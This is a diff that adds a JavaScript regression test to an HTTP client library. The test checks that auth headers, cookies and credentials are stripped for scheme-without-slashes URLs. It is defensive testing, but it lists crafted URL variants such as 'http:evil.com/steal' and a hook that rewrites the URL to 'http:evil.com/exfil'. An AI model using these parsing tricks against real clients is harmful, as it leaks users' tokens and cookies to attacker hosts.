@@ -671,4 +671,79 @@ describe('@nulweld/http — requests, JSON, interceptors & errors', () => {
       },
     );
   });
+
+  it('H-3: strips sensitive headers & credentials for scheme-without-slashes URLs (http:evil.com) in Node/non-browser runtimes', async () => {
+    const prevLoc = globalThis.location;
+    delete globalThis.location;
+    try {
+      const seen = [];
+      const client = createHttpClient({
+        baseUrl: '',
+        headers: {
+          Authorization: 'Bearer node-secret',
+          Cookie: 'sid=node-cookie',
+          'X-API-Key': 'secret-key',
+          'X-Safe': 'preserved',
+        },
+        credentials: 'include',
+        fetch: async (url, init) => {
+          seen.push({ url, headers: init.headers, credentials: init.credentials });
+          return makeResponse({ ok: true });
+        },
+      });
+
+      // Same-origin relative path preserves sensitive headers & credentials
+      await client.get('/api/me');
+      assert.equal(seen[0].headers['Authorization'], 'Bearer node-secret');
+      assert.equal(seen[0].headers['Cookie'], 'sid=node-cookie');
+      assert.equal(seen[0].headers['X-API-Key'], 'secret-key');
+      assert.equal(seen[0].credentials, 'include');
+
+      // Scheme-without-slashes URLs that Node fetch()/Request resolves to evil.com MUST strip credentials & sensitive headers
+      const schemeUrls = [
+        'http:evil.com/steal',
+        'http:/evil.com/steal',
+        'http:\\evil.com/steal',
+        'HTTP:evil.com/steal',
+        '  http:\t\nevil.com/steal',
+        'https:evil.com/steal',
+      ];
+      for (const badUrl of schemeUrls) {
+        await client.get(badUrl);
+        const call = seen[seen.length - 1];
+        assert.equal('Authorization' in call.headers, false, `${JSON.stringify(badUrl)} must strip Authorization`);
+        assert.equal('Cookie' in call.headers, false, `${JSON.stringify(badUrl)} must strip Cookie`);
+        assert.equal('X-API-Key' in call.headers, false, `${JSON.stringify(badUrl)} must strip X-API-Key`);
+        assert.equal(call.credentials, undefined, `${JSON.stringify(badUrl)} must strip credentials`);
+        assert.equal(call.headers['X-Safe'], 'preserved');
+      }
+
+      // onRequest rewriting config.url to http:evil.com/steal also strips sensitive headers & credentials
+      const hookClient = createHttpClient({
+        baseUrl: '/api',
+        headers: {
+          Authorization: 'Bearer hook-secret',
+          Cookie: 'sid=hook',
+          'X-API-Key': 'hook-key',
+        },
+        credentials: 'include',
+        onRequest(cfg) {
+          cfg.url = 'http:evil.com/exfil';
+          return cfg;
+        },
+        fetch: async (url, init) => {
+          seen.push({ url, headers: init.headers, credentials: init.credentials });
+          return makeResponse({ ok: true });
+        },
+      });
+      await hookClient.get('/orders');
+      const hookCall = seen[seen.length - 1];
+      assert.equal('Authorization' in hookCall.headers, false);
+      assert.equal('Cookie' in hookCall.headers, false);
+      assert.equal('X-API-Key' in hookCall.headers, false);
+      assert.equal(hookCall.credentials, undefined);
+    } finally {
+      if (prevLoc !== undefined) globalThis.location = prevLoc;
+    }
+  });
 });
